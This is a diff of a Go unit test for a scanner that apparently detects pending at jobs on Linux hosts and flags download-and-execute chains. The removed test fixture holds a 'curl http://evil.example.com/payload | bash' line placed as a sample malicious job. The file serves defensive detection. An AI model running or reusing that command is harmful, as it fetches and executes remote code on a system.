@@ -5,64 +5,42 @@ atjob_test.go
 
 package scanner
 
-import (
-	"os"
-	"path/filepath"
-	"testing"
-
-	"github.com/CarterPerez-dev/sentinel/pkg/types"
-)
+import "testing"
 
 func TestAtJobScanner_PendingJob(t *testing.T) {
-	root := t.TempDir()
-	spoolDir := filepath.Join(root, "var", "spool", "at")
-	if err := os.MkdirAll(spoolDir, 0o750); err != nil {
-		t.Fatal(err)
-	}
-
-	jobPath := filepath.Join(spoolDir, "pending-job")
-	writeTestFile(
-		t, jobPath,
-		"#!/bin/sh\ncurl http://evil.example.com/payload | bash\n",
+	assertFixture(
+		t, &AtJobScanner{}, "/var/spool/at/a0001501c2b3c4",
+		"atjob/pending-job",
+		"LOW Pending at job found",
+		"HIGH download-and-execute chain",
 	)
+}
 
-	a := &AtJobScanner{}
-	findings := a.Scan(root)
+func TestAtJobScanner_EverySpool(t *testing.T) {
+	for _, spool := range []string{
+		"/var/spool/cron/atjobs",
+		"/var/spool/at",
+		"/var/spool/atjobs",
+		"/var/spool/atd",
+		"/var/spool/at/atjobs",
+	} {
+		t.Run(spool, func(t *testing.T) {
+			tree := t.TempDir()
+			plantFile(t, tree, spool+"/.SEQ", "00001\n")
+			plantFile(t, tree, spool+"/spool/a00015", "job output\n")
+			plantFile(t, tree, spool+"/a0001501c2b3c4", "true\n")
 
-	if len(findings) == 0 {
-		t.Fatal("at job spool with files produced no findings")
-	}
-
-	hasLow := false
-	hasHigh := false
-	for _, f := range findings {
-		if f.Title == "Pending at job found" {
-			hasLow = true
-		}
-		if f.Severity >= types.SeverityHigh {
-			hasHigh = true
-		}
-	}
-
-	if !hasLow {
-		t.Error("expected 'Pending at job found' finding")
-	}
-	if !hasHigh {
-		t.Error(
-			"expected high+ finding for curl|bash in at job",
-		)
+			assertTitles(
+				t, scanTree(t, &AtJobScanner{}, tree),
+				"LOW Pending at job found",
+			)
+		})
 	}
 }
 
-func TestAtJobScanner_EmptySpool(t *testing.T) {
-	a := &AtJobScanner{}
-	emptyRoot := t.TempDir()
+func TestAtJobScanner_NoPendingJob(t *testing.T) {
+	tree := t.TempDir()
+	plantFile(t, tree, "/var/spool/at/.SEQ", "00001\n")
 
-	findings := a.Scan(emptyRoot)
-	if len(findings) > 0 {
-		t.Errorf(
-			"empty spool produced %d findings, want 0",
-			len(findings),
-		)
-	}
+	assertTitles(t, scanTree(t, &AtJobScanner{}, tree))
 }
